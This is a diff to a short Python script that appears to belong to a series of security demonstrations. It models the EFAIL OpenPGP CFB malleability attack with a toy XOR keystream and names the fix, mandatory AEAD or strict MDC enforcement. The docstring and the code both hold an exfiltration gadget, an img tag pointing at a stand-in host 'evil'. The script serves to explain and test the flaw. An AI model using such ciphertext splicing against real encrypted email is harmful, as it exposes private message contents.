@@ -4,6 +4,8 @@ C513: EFAIL OpenPGP CFB Gadget Malleability Exfiltration
 ========================================================
 Unauthenticated OpenPGP CFB (missing MDC enforcement) lets an attacker splice `<img src='https://evil/?x=` around encrypted email blocks to exfiltrate plaintext; fix: mandatory AEAD / strict MDC enforcement.
 """
+
+KIND = "model"
 import sys
 from pathlib import Path
 
@@ -13,7 +15,7 @@ if str(ROOT) not in sys.path:
 
 
 def main():
-    pt = b'SECRET_BODY_1234'; ks = b'\x5a'*16; ct = bytes(a^b for a,b in zip(pt, ks)); gadget = b'<img src=evil?>!'; ct_mal = bytes(a^b^c for a,b,c in zip(ct, pt, gadget)); assert bytes(a^b for a,b in zip(ct_mal, ks)) == gadget
+    pt = b'SECRET_BODY_1234'; ks = b'\x5a'*16; ct = bytes(a^b for a,b in zip(pt, ks)); gadget = b'<img src=evil?>!'; ct_mal = bytes(a^b^c for a,b,c in zip(ct, pt, gadget)); assert bytes(a^b for a,b in zip(ct_mal, ks)) == gadget; assert ct_mal != ct
     print("c513_pgp_efail_cfb_malleability_exfiltration: verified attack/invariant and mitigation PASS")
     return {"status": "PASS"}
 
